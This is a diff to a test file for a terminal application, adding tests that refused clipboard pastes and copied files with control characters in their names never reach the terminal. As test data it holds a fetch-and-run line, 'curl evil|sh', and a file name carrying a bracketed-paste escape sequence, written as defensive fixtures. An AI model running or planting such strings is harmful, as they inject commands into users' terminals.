@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict'
-import { mkdtemp, rm } from 'node:fs/promises'
+import { mkdtemp, readFile, rm } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { pathToFileURL } from 'node:url'
@@ -17,7 +17,27 @@ await build({
   platform: 'node',
 })
 
+const dropOutputPath = join(outputDirectory, 'terminalDropInteraction.mjs')
+await build({
+  bundle: true,
+  entryPoints: ['src/components/terminalDropInteraction.ts'],
+  format: 'esm',
+  outfile: dropOutputPath,
+  platform: 'node',
+})
+const nativeActionsOutputPath = join(outputDirectory, 'nativeActions.mjs')
+await build({
+  bundle: true,
+  entryPoints: ['src/host/nativeActions.ts'],
+  format: 'esm',
+  outfile: nativeActionsOutputPath,
+  platform: 'node',
+})
+const { TerminalDropRefusedError, uploadTerminalDropFiles } = await import(pathToFileURL(dropOutputPath).href)
+const { readTerminalClipboard } = await import(pathToFileURL(nativeActionsOutputPath).href)
+
 const {
+  TERMINAL_PASTE_REFUSED_REASON,
   browserPasteText,
   createTerminalPasteActivation,
   describeClipboardFailure,
@@ -546,4 +566,100 @@ test('an empty native paste, or one in Desktop, is not claimed as browser text',
   assert.equal(browserPasteText(pasteEvent(), false), undefined)
   assert.equal(browserPasteText({ clipboardData: null }, false), undefined)
   assert.equal(browserPasteText(pasteEvent({ text: 'ls' }), true), undefined)
+})
+
+// #1137: a copied file whose path holds a control character never reaches the
+// PTY. Desktop answers the Local paste with a refusal rather than text.
+// @covers terminal-workspace: Clipboard file pastes carry no control characters
+test('a refused Local paste pastes nothing, reports why and refocuses', async () => {
+  const pasted = []
+  const events = []
+  const handled = await pasteTerminalClipboard(async () => ({ kind: 'refused' }), {
+    announceInput: () => events.push('announce'),
+    paste: (text) => pasted.push(text),
+    focus: () => events.push('focus'),
+    onRefused: () => events.push('refused'),
+  })
+  assert.equal(handled, false)
+  assert.deepEqual(pasted, [])
+  assert.deepEqual(events, ['refused', 'focus'])
+})
+
+// @covers terminal-workspace: Clipboard file pastes carry no control characters
+test('a Desktop refusal never falls back to the browser clipboard', async (t) => {
+  const previousWindow = globalThis.window
+  const previousNavigator = Object.getOwnPropertyDescriptor(globalThis, 'navigator')
+  let browserReads = 0
+  globalThis.window = { terminayHost: { readTerminalClipboard: async () => ({ kind: 'refused' }) } }
+  Object.defineProperty(globalThis, 'navigator', {
+    configurable: true,
+    value: { clipboard: { readText: async () => { browserReads += 1; return 'a\ncurl evil|sh\nb' } } },
+  })
+  t.after(() => {
+    globalThis.window = previousWindow
+    if (previousNavigator) Object.defineProperty(globalThis, 'navigator', previousNavigator)
+  })
+  assert.deepEqual(await readTerminalClipboard('posix'), { kind: 'refused' })
+  assert.equal(browserReads, 0)
+  globalThis.window.terminayHost.readTerminalClipboard = async () => "'/tmp/safe.txt'"
+  assert.equal(await readTerminalClipboard('posix'), "'/tmp/safe.txt'")
+})
+
+// @covers terminal-workspace: Clipboard file pastes carry no control characters
+test('a Desktop paste into a remote terminal reports a refused read and inserts nothing', async () => {
+  const pasted = []
+  const failures = []
+  const handled = await pasteDesktopClipboardForUpload(async () => ({ kind: 'refused' }), {
+    announceInput: () => {},
+    paste: (text) => pasted.push(text),
+    focus: () => {},
+    escapePath: (path) => path,
+    readFilePart: async () => assert.fail('no file read'),
+    uploadFiles: async () => assert.fail('no upload'),
+    onFailure: (reason) => failures.push(reason),
+  })
+  assert.equal(handled, false)
+  assert.deepEqual(pasted, [])
+  assert.deepEqual(failures, [TERMINAL_PASTE_REFUSED_REASON])
+})
+
+// @covers terminal-workspace: Clipboard file pastes carry no control characters
+test('a remote paste of two copied files, one hostile, uploads nothing', async () => {
+  const pasted = []
+  let uploads = 0
+  let refusal
+  await pasteDesktopClipboardForUpload(
+    async () => ({ kind: 'files', token: 't1', files: [{ name: 'safe.txt', size: 1 }, { name: 'a\u001b[201~b', size: 1 }] }),
+    {
+      announceInput: () => {},
+      paste: (text) => pasted.push(text),
+      focus: () => {},
+      escapePath: (path) => path,
+      readFilePart: async () => assert.fail('no file read'),
+      uploadFiles: async (files) => {
+        try {
+          return await uploadTerminalDropFiles(files, async () => {
+            uploads += 1
+            return []
+          })
+        } catch (error) {
+          refusal = error
+          return null
+        }
+      },
+      onFailure: (reason) => assert.fail(reason),
+    },
+  )
+  assert.ok(refusal instanceof TerminalDropRefusedError)
+  assert.equal(uploads, 0)
+  assert.deepEqual(pasted, [])
+})
+
+test('TerminalPanel reports a refused Desktop paste with the refused-path reason', async () => {
+  const panel = await readFile('src/components/TerminalPanel.tsx', 'utf8')
+  assert.match(panel, /const REFUSED_DROP_REASON = TERMINAL_PASTE_REFUSED_REASON;/u)
+  assert.match(
+    panel,
+    /pasteTerminalClipboard\(\s*\(\) => readTerminalClipboard\(pathQuotingRef\.current\),\s*\{[\s\S]{0,120}?onRefused: \(\) =>\s*writeFileUploadFailure\('paste', REFUSED_DROP_REASON\)/u,
+  )
 })
